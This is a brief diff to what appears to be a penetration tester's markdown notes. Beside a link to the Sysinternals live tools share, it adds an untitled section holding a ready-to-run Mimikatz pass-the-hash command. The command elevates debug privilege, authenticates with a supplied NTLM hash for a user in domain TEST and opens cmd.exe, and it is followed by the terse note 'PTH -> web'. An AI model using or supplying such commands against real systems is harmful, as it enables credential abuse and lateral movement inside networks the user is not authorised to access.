@@ -36,3 +36,6 @@
 ### Remote sysinternals
 `\\live.sysinternals.com\tools\`
 
+### 
+`privilege::debug sekurlsa::pth /user:pth /ntlm:57f5f9f45e6783753407ae3a8b13b032 /domain:TEST /run:cmd.exe   `
+PTH -> web 
